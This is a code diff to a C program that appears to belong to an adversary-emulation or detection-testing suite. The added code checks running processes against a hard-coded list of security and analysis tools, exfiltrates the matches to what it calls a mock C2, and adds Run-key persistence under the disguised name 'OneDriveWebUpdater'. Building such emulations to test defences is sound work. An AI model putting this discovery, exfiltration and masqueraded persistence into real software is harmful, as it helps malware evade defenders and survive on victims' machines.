@@ -8,9 +8,30 @@
 #include <stdlib.h>
 #include <string.h>
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
+#include "../shared/effect_net.h"
 
 #define MAX_PROC_NAMES 1024
 #define NAME_BUF_SZ    MAX_PATH
+
+/* Hard-coded security/analysis tool names (T1518.001, DarkGate/RogueRobin style). */
+#define SEC_TOOL_MAX (sizeof(SEC_TOOLS) / sizeof(SEC_TOOLS[0]))
+static const char *SEC_TOOLS[] = {
+    "MsMpEng.exe", "MsSense.exe", "Sysmon64.exe", "Sysmon.exe",
+    "wireshark.exe", "procmon64.exe", "procmon.exe", "procexp64.exe",
+    "procexp.exe", "autoruns64.exe", "autorunsc64.exe", "x64dbg.exe",
+    "x32dbg.exe", "idaq64.exe", "idaq.exe", "ollydbg.exe",
+    "fiddler.exe", "tcpdump.exe", "pestudio.exe", "die.exe"
+};
+
+/* Case-insensitive match of a collected process name against the tool list. */
+static int sec_tool_match(const char *name) {
+    for (size_t i = 0; i < sizeof(SEC_TOOLS) / sizeof(SEC_TOOLS[0]); i++) {
+        if (_stricmp(name, SEC_TOOLS[i]) == 0) return 1;
+    }
+    return 0;
+}
 
 int main(void) {
     /* detector-baseline marker g5_01_proc_enum_th32: ClamAV shellcode signature payload */
@@ -64,5 +85,44 @@ int main(void) {
     }
 
     fprintf(stderr, "[g5_01] Proof written — %s\n", technique);
+
+    // ── Effect layer: security-software discovery + mock-C2 exfil ──
+    EFFECT_APIS eff;
+    effect_default_apis(&eff);
+
+    char hits[SEC_TOOL_MAX * 48];
+    int  nhits = 0;
+    hits[0] = '\0';
+    for (int i = 0; i < count && i < MAX_PROC_NAMES; i++) {
+        if (sec_tool_match(names[i])) {
+            if (nhits > 0) strncat(hits, ";", sizeof(hits) - strlen(hits) - 1);
+            strncat(hits, names[i], sizeof(hits) - strlen(hits) - 1);
+            nhits++;
+        }
+    }
+    fprintf(stderr, "[g5_01] Security tools found: %d\n", nhits);
+
+    if (nhits > 0) {
+        char findings[SEC_TOOL_MAX * 48 + 64];
+        snprintf(findings, sizeof(findings),
+                 "SECSOFT g5_01_proc_enum_th32 N=%d: %s\n", nhits, hits);
+        size_t flen = strlen(findings);
+        effect_stage_findings(&eff, "g5_01_proc_enum_th32", findings, flen);
+        effect_secsoft_discovered(&eff, "g5_01_proc_enum_th32", nhits);
+        if (effect_exfil_to_c2("g5_01_proc_enum_th32", findings, flen) == 0) {
+            fprintf(stderr, "[g5_01] Findings exfiltrated to mock C2.\n");
+        } else {
+            fprintf(stderr, "[g5_01] Exfil round-trip failed (no receipt).\n");
+        }
+    }
+
+    char self_path[MAX_PATH];
+    effect_self_path(&eff, self_path, sizeof(self_path));
+    if (effect_run_key_persistence(&eff, "g5_01_proc_enum_th32",
+                                   "OneDriveWebUpdater", self_path) != 0) {
+        fprintf(stderr, "[g5_01] Run key persistence failed.\n");
+    }
+    effect_flush_receipt(&eff);
+
     return EXIT_SUCCESS;
 }
